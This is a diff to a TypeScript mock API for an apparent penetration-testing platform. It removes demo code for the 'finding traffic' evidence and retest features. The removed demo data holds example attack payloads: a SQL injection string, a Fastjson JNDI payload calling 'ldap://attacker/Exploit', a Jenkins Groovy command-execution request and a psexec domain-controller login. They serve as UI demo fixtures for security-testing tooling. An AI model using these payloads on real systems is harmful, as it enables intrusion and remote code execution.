@@ -16,10 +16,6 @@ import type {
   Company,
   CompanyScopeRule,
   Conversation,
-  EvidenceBodyPreview,
-  FindingRetest,
-  FindingTraffic,
-  FindingTrafficBinding,
   IntentAsset,
   ScopeRow,
   Task,
@@ -30,8 +26,6 @@ import type {
   TaskLLMResolution,
   TaskScopeRow,
   TaskTemplate,
-  TrafficEvidenceRole,
-  TrafficEvidenceSnapshot,
 } from "../types";
 import * as D from "./data";
 
@@ -48,165 +42,6 @@ const mockLLMRecords = structuredClone(D.llmRecords);
 const mockTaskTemplates = structuredClone(D.taskTemplates);
 const mockTaskCategories = structuredClone(D.taskCategories);
 const mockConversations = structuredClone(D.conversations);
-const mockRetests: FindingRetest[] = [];
-const mockRetestMessages: Record<number, Activity[]> = {};
-
-// ── Linked traffic evidence (finding traffic) ───────────────────────────────
-// The backend stores request/response snapshots in the evidence table for FindingTrafficPanel.
-// Some demo findings have preset bindings to captured traffic (data.traffic.exchanges);
-// other findings return empty bindings. These routes ensure bindings.length is always available.
-const mockExchangeById = new Map((D.traffic.exchanges ?? []).map((exchange) => [exchange.id, exchange]));
-
-interface MockBindingSeed {
-  traffic_id: string;
-  role: TrafficEvidenceRole;
-  note?: string;
-}
-
-// Preset traffic evidence per finding (finding id → captured traffic bindings).
-// Requests match each finding to provide realistic linked traffic in demo details.
-const mockFindingTrafficSeeds: Record<string, MockBindingSeed[]> = {
-  "f-1": [
-    {
-      traffic_id: "x-2",
-      role: "proof",
-      note: "Injection payload in the q parameter; the response exposes an MSSQL error.",
-    },
-  ],
-  "f-2": [
-    { traffic_id: "x-8", role: "baseline", note: "Own order id=1001, used as a normal baseline." },
-    { traffic_id: "x-9", role: "proof", note: "Changing id to 1002 exposes another user's order." },
-  ],
-  "f-12": [
-    { traffic_id: "x-15", role: "proof", note: "Fastjson @type JNDI payload triggers a callback." },
-    { traffic_id: "x-16", role: "verification", note: "A second request confirms command execution." },
-  ],
-  "f-15": [
-    { traffic_id: "x-17", role: "baseline", note: "Jenkins Script Console is accessible without authentication." },
-    { traffic_id: "x-18", role: "proof", note: "scriptText executes a Groovy command and returns SYSTEM." },
-  ],
-  "f-17": [{ traffic_id: "x-19", role: "proof", note: "psexec logs in to domain controller DC01 as svc_deploy." }],
-};
-
-// Fixed demo message bodies keep the Request/Response panels populated.
-const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
-  "x-2": {
-    req: "q=1' AND 1=CONVERT(int,@@version)--",
-    resp: '{"error":"Conversion failed when converting the nvarchar value \'Microsoft SQL Server 2019 ...\' to data type int."}',
-  },
-  "x-8": { req: "", resp: '{"order_id":1001,"user_id":42,"amount":199.00}' },
-  "x-9": {
-    req: "",
-    resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Chaoyang District, Beijing ****","phone":"138****6021"}',
-  },
-  "x-15": {
-    req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
-    resp: '{"status":"error","message":"internal server error"}',
-  },
-  "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
-  "x-17": { req: "", resp: "<html><title>Jenkins Script Console</title>..." },
-  "x-18": { req: "script=println 'whoami'.execute().text", resp: "nt authority\\system" },
-  "x-19": { req: "[psexec] acme/svc_deploy@10.10.10.10", resp: "[*] Got SYSTEM on DC01" },
-};
-
-// Runtime state: finding id → mutable in-memory bindings, initialized from seeds on first access.
-const mockFindingTraffic: Record<string, FindingTrafficBinding[]> = {};
-const mockFindingTrafficVersion: Record<string, number> = {};
-let mockBindingSeq = 900;
-
-function mockBuildSnapshot(trafficId: string): TrafficEvidenceSnapshot {
-  const exchange = mockExchangeById.get(trafficId);
-  const capturedAt = exchange ? Math.floor(Date.parse(exchange.ts) / 1000) : 0;
-  let pathAndQuery = "/";
-  try {
-    if (exchange) pathAndQuery = new URL(exchange.url).pathname + new URL(exchange.url).search;
-  } catch {
-    // Fall back to the root path.
-  }
-  const body = mockEvidenceBodies[trafficId];
-  return {
-    id: `snap-${trafficId}`,
-    source_traffic_id: trafficId,
-    captured_at: capturedAt,
-    url: exchange?.url ?? "",
-    method: exchange?.method ?? "GET",
-    status: exchange?.status ?? 0,
-    content_type: exchange?.content_type ?? "",
-    req_head: `${exchange?.method ?? "GET"} ${pathAndQuery} HTTP/1.1\nHost: ${exchange?.host ?? ""}`,
-    resp_head: `HTTP/1.1 ${exchange?.status ?? 0}\nContent-Type: ${exchange?.content_type ?? ""}`,
-    req_hash: `req-${trafficId}`,
-    resp_hash: `resp-${trafficId}`,
-    req_len: body ? new TextEncoder().encode(body.req).length : 0,
-    resp_len: exchange?.resp_len ?? (body ? new TextEncoder().encode(body.resp).length : 0),
-  };
-}
-
-function mockTrafficBindings(findingID: string): FindingTrafficBinding[] {
-  if (!mockFindingTraffic[findingID]) {
-    const seeds = mockFindingTrafficSeeds[findingID] ?? [];
-    mockFindingTraffic[findingID] = seeds.map((seed, index) => ({
-      id: String(++mockBindingSeq),
-      finding_id: findingID,
-      snapshot_id: `snap-${seed.traffic_id}`,
-      role: seed.role,
-      note: seed.note ?? "",
-      position: index,
-      created_at: new Date(Date.now() - (seeds.length - index) * 1000).toISOString(),
-      snapshot: mockBuildSnapshot(seed.traffic_id),
-    }));
-    mockFindingTrafficVersion[findingID] = 1;
-  }
-  return mockFindingTraffic[findingID];
-}
-
-function mockTrafficSummary(findingID: string): FindingTraffic {
-  const bindings = mockTrafficBindings(findingID).map((binding, index) => ({
-    ...binding,
-    position: index,
-    // Strip message headers from list/summary responses, matching backend trafficSummary.
-    snapshot: { ...binding.snapshot, req_head: "", resp_head: "" },
-  }));
-  const version = mockFindingTrafficVersion[findingID] ?? 1;
-  return { finding_id: findingID, version, report_version: version, bindings };
-}
-
-function mockTrafficCount(findingID: string): number {
-  return mockTrafficBindings(findingID).length;
-}
-
-function mockEvidencePreview(text: string): EvidenceBodyPreview {
-  return { content: text, offset: 0, total: text.length, next_offset: text.length, truncated: false, binary: false };
-}
-
-function advanceMockRetests() {
-  for (const retest of mockRetests) {
-    if (retest.status !== "running" || retest.conversation_id == null) continue;
-    if (Date.now() - Date.parse(retest.created_at) < 15000) continue;
-    retest.status = "completed";
-    retest.verdict = "inconclusive";
-    retest.summary = "The demo did not run a real verification, so the finding's current status cannot be confirmed.";
-    retest.evidence =
-      "### Demo record\n\nThe original finding is linked. This environment has no live Agent and sent no requests to the target; run a retest in an actual deployment.";
-    retest.finished_at = new Date().toISOString();
-    mockRetestMessages[retest.conversation_id].push({
-      seq: 3,
-      worker: "retester",
-      ts: retest.finished_at,
-      kind: "text",
-      summary: retest.summary,
-      detail: retest.evidence,
-    });
-  }
-}
-
-function stopMockRetest(conversationID: number) {
-  for (const retest of mockRetests) {
-    if (retest.conversation_id !== conversationID || !["pending", "running"].includes(retest.status)) continue;
-    retest.status = "stopped";
-    retest.finished_at = new Date().toISOString();
-    retest.error = "Demo retest stopped";
-  }
-}
 const mockIntents = structuredClone(D.intents);
 const mockCompanies = structuredClone(D.companies);
 const mockAssets = structuredClone(D.assets);
@@ -1013,7 +848,6 @@ function parseBody(body?: BodyInit | null): Record<string, unknown> {
 }
 
 export async function mockHandle<T>(method: string, rawPath: string, body?: BodyInit | null): Promise<T> {
-  advanceMockRetests();
   await delay();
   const [path, qs] = rawPath.split("?");
   const q = new URLSearchParams(qs ?? "");
@@ -1945,161 +1779,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       page_size: pageSize,
     };
   }
-  if (path === "/exploration/findings/retests/active" && m === "GET") {
-    return {
-      retests: mockRetests
-        .filter((item) => ["pending", "running"].includes(item.status) && item.conversation_id != null)
-        .map((item) => ({
-          id: item.id,
-          finding_id: D.findings[item.finding_id - 1].id,
-          conversation_id: item.conversation_id,
-          status: item.status,
-        })),
-    };
-  }
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "retests") {
-    const finding = mockFindings.find((item) => item.id === seg[2]);
-    if (!finding) throw new Error("Finding not found");
-    const findingID = D.findings.findIndex((item) => item.id === finding.id) + 1;
-    if (m === "GET") return { retests: structuredClone(mockRetests.filter((item) => item.finding_id === findingID)) };
-    if (m === "POST") {
-      const existing = mockRetests.find(
-        (item) => item.finding_id === findingID && ["pending", "running"].includes(item.status),
-      );
-      if (existing) return { retest: structuredClone(existing), created: false };
-      const now = new Date().toISOString();
-      const conversationID = mockConversations.reduce((max, item) => Math.max(max, item.id), 0) + 1;
-      mockConversations.unshift({
-        id: conversationID,
-        agent_key: "retester",
-        title: `Retest #${finding.id} · ${finding.name || finding.vulnclass}`,
-        pinned: false,
-        created_at: now,
-        updated_at: now,
-      });
-      const retest: FindingRetest = {
-        id: mockRetests.length + 1,
-        finding_id: findingID,
-        conversation_id: conversationID,
-        status: "running",
-        verdict: "",
-        notes: String(b.notes ?? ""),
-        summary: "",
-        evidence: "",
-        error: "",
-        created_at: now,
-        started_at: now,
-        finished_at: null,
-      };
-      mockRetests.unshift(retest);
-      mockRetestMessages[conversationID] = [
-        {
-          seq: 1,
-          worker: "retester",
-          ts: now,
-          kind: "user",
-          summary: `Please retest finding #${finding.id}`,
-          detail: retest.notes,
-        },
-        {
-          seq: 2,
-          worker: "retester",
-          ts: now,
-          kind: "text",
-          summary: "Demo retest in progress (no requests sent to the target)",
-          detail: "Demo retest in progress (no requests sent to the target)",
-        },
-      ];
-      return { retest: structuredClone(retest), created: true };
-    }
-  }
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "deepen" && m === "POST") {
-    const finding = mockFindings.find((candidate) => candidate.id === seg[2]);
-    const description = String(b.description ?? "").trim();
-    if (!description) throw new Error("description is required");
-    if ([...description].length > 4000) throw new Error("description must be at most 4000 characters");
-    if (!finding) throw new Error("finding not found");
-    if (!finding.task_id || !mockTasks.some((candidate) => candidate.id === finding.task_id)) {
-      throw new Error("finding origin task or node is no longer available");
-    }
-    return {
-      task_id: finding.task_id,
-      intent_id: `mock-deepen-${Date.now()}`,
-      state: "open",
-      queued: false,
-    };
-  }
-  // Linked traffic evidence: list / bind / edit / unbind / reorder / message details (demo memory).
-  // seg = ["exploration","findings",<id>,"traffic", ...]
-  if (seg[0] === "exploration" && seg[1] === "findings" && seg[3] === "traffic") {
-    const findingID = seg[2];
-    if (!mockFindings.some((item) => item.id === findingID)) throw new Error("Finding not found");
-    const bindings = mockTrafficBindings(findingID);
-    const bumpVersion = () => {
-      mockFindingTrafficVersion[findingID] = (mockFindingTrafficVersion[findingID] ?? 1) + 1;
-    };
-
-    // Message details: GET /traffic/{binding_id}
-    if (seg.length === 5 && seg[4] !== "order" && m === "GET") {
-      const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("Evidence not found");
-      const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
-      return {
-        binding: structuredClone(binding),
-        request: mockEvidencePreview(body.req),
-        response: mockEvidencePreview(body.resp),
-      };
-    }
-    // Message body pagination: GET /traffic/{binding_id}/body; demo bodies have no continuation pages.
-    if (seg.length === 6 && seg[5] === "body" && m === "GET") {
-      const binding = bindings.find((item) => item.id === seg[4]);
-      if (!binding) throw new Error("Evidence not found");
-      const body = mockEvidenceBodies[binding.snapshot.source_traffic_id] ?? { req: "", resp: "" };
-      const side = q.get("side") === "request" ? body.req : body.resp;
-      return mockEvidencePreview(side);
-    }
-    // Bind traffic: POST /traffic
-    if (seg.length === 4 && m === "POST") {
-      const refs = Array.isArray(b.traffic_refs) ? (b.traffic_refs as MockBindingSeed[]) : [];
-      for (const ref of refs) {
-        if (!ref.traffic_id || bindings.some((item) => item.snapshot.source_traffic_id === ref.traffic_id)) continue;
-        bindings.push({
-          id: String(++mockBindingSeq),
-          finding_id: findingID,
-          snapshot_id: `snap-${ref.traffic_id}`,
-          role: ref.role ?? "supporting",
-          note: ref.note ?? "",
-          position: bindings.length,
-          created_at: new Date().toISOString(),
-          snapshot: mockBuildSnapshot(ref.traffic_id),
-        });
-      }
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // Reorder: PUT /traffic/order
-    if (seg.length === 5 && seg[4] === "order" && m === "PUT") {
-      const order = Array.isArray(b.binding_ids) ? (b.binding_ids as string[]) : [];
-      bindings.sort((left, right) => order.indexOf(left.id) - order.indexOf(right.id));
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // Edit note / unbind: PATCH|DELETE /traffic/{binding_id}
-    if (seg.length === 5 && (m === "PATCH" || m === "DELETE")) {
-      const index = bindings.findIndex((item) => item.id === seg[4]);
-      if (index < 0) throw new Error("Evidence not found");
-      if (m === "DELETE") {
-        bindings.splice(index, 1);
-      } else {
-        if (typeof b.role === "string") bindings[index].role = b.role as TrafficEvidenceRole;
-        if (typeof b.note === "string") bindings[index].note = b.note;
-      }
-      bumpVersion();
-      return mockTrafficSummary(findingID);
-    }
-    // List: GET /traffic
-    return mockTrafficSummary(findingID);
-  }
   // Individual finding: GET details / PATCH status, severity, name, or class (mutates demo memory).
   if (seg[0] === "exploration" && seg[1] === "findings" && seg.length === 3 && seg[2] !== "stats") {
     const f = mockFindings.find((x) => x.id === seg[2]);
@@ -2121,7 +1800,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     return {
       ...f,
       finding_id: f.id,
-      traffic_count: mockTrafficCount(f.id),
       ...(inherited ? { inherited: true, source_task_id: f.task_id } : {}),
     };
   }
@@ -2132,7 +1810,6 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       ...f,
       report: undefined,
       finding_id: f.id,
-      traffic_count: mockTrafficCount(f.id),
     });
     if (task) {
       const owner = mockTasks.find((item) => item.id === task);
@@ -2319,14 +1996,7 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (path === "/conversations" && m === "GET") {
     sortMockConversations();
     return {
-      conversations: structuredClone(
-        mockConversations.map((conversation) => ({
-          ...conversation,
-          running: mockRetests.some(
-            (item) => item.conversation_id === conversation.id && ["pending", "running"].includes(item.status),
-          ),
-        })),
-      ),
+      conversations: structuredClone(mockConversations.map((conversation) => ({ ...conversation, running: false }))),
     };
   }
   if (path === "/conversations" && m === "POST") {
@@ -2358,10 +2028,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   }
   if (seg[0] === "conversations" && seg.length === 2 && m === "DELETE") {
     const id = Number(seg[1]);
-    stopMockRetest(id);
     const index = mockConversations.findIndex((item) => item.id === id);
     if (index >= 0) mockConversations.splice(index, 1);
-    for (const retest of mockRetests) if (retest.conversation_id === id) retest.conversation_id = null;
     return { deleted: id };
   }
   if (path === "/conversations/delete/batch" && m === "POST") {
@@ -2372,27 +2040,21 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       const index = mockConversations.findIndex((item) => item.id === id);
       if (index < 0) return { id, ok: false, error: "conversation not found" };
       mockConversations.splice(index, 1);
-      stopMockRetest(id);
-      for (const retest of mockRetests) if (retest.conversation_id === id) retest.conversation_id = null;
       return { id, ok: true };
     });
     return { items };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 3 && m === "GET") {
-    const items = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
-    const running = mockRetests.some(
-      (item) => item.conversation_id === Number(seg[1]) && ["pending", "running"].includes(item.status),
-    );
-    return { items, cursor: items.length ? items[items.length - 1].seq : 0, running };
+    const items = D.conversationMessages[Number(seg[1])] ?? [];
+    return { items, cursor: items.length ? items[items.length - 1].seq : 0, running: false };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && seg.length === 4) {
-    const msgs = mockRetestMessages[Number(seg[1])] ?? D.conversationMessages[Number(seg[1])] ?? [];
+    const msgs = D.conversationMessages[Number(seg[1])] ?? [];
     const a = msgs.find((x) => x.seq === Number(seg[3]));
     return { detail: a?.detail ?? a?.summary ?? "" };
   }
   if (seg[0] === "conversations" && seg[2] === "messages" && m === "POST") return { status: "ok" };
   if (seg[0] === "conversations" && seg[2] === "stop") {
-    stopMockRetest(Number(seg[1]));
     return { status: "stopped" };
   }
 
